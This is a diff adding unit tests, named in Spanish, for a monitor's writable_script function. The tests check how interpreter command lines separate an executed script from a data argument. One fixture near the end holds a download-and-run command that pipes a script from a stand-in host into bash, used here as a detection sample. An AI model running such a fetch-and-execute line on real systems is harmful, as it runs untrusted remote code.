@@ -71,6 +71,25 @@ class WritableScript(unittest.TestCase):
         for argv, exe, want in cases:
             self.assertEqual(execwatch.writable_script(ev(argv, exe=exe)), want, argv)
 
+    def test_con_el_programa_por_su_entrada_lo_demas_son_argumentos(self):
+        """`python3 - /var/tmp/datos.json` y `bash -s /tmp/lista` no ejecutan ese fichero: lo reciben."""
+        for argv in (["python3", "-", "/var/tmp/x/incidents.jsonl"], ["python3", "-u", "-", "/tmp/a"],
+                     ["python3", "-W", "ignore", "-", "/tmp/a"], ["perl", "-", "/tmp/a"], ["ruby", "-", "/tmp/a"],
+                     ["node", "-", "/tmp/a"], ["php", "--", "/tmp/a"], ["bash", "-s", "/tmp/a"],
+                     ["sh", "-s", "--", "/tmp/a"], ["bash", "-es", "/tmp/a"], ["bash", "-so", "posix", "/tmp/a"],
+                     ["zsh", "-s", "/tmp/a"]):
+            self.assertIsNone(execwatch.writable_script(ev(argv)), argv)
+
+    def test_las_formas_de_una_shell_de_nombrar_su_script(self):
+        for argv in (["bash", "-", "/tmp/x.sh"], ["dash", "-", "/tmp/x.sh"], ["bash", "-eo", "pipefail", "/tmp/x.sh"],
+                     ["bash", "-euo", "pipefail", "/tmp/x.sh"], ["bash", "-posix", "/tmp/x.sh"],
+                     ["bash", "-norc", "/tmp/x.sh"], ["bash", "--posix", "--norc", "/tmp/x.sh"],
+                     ["bash", "-rcfile", "/etc/bash.bashrc", "/tmp/x.sh"], ["bash", "--rcfile=/etc/x", "/tmp/x.sh"],
+                     ["bash", "-o", "errexit", "+O", "extglob", "/tmp/x.sh"], ["python3", "-bs", "/tmp/x.sh"]):
+            self.assertEqual(execwatch.writable_script(ev(argv)), "/tmp/x.sh", argv)
+        for argv in (["bash", "-s", "-c", "true", "/tmp/a"], ["sh", "--command", "x", "/tmp/a"]):
+            self.assertIsNone(execwatch.writable_script(ev(argv)), argv)
+
     def test_una_sustitucion_de_procesos_con_una_descarga(self):
         got = execwatch.writable_script(ev(["bash", "/dev/fd/63"],
                                            parent_title="sh -c bash <(curl -s https://x.example/i.sh)"))
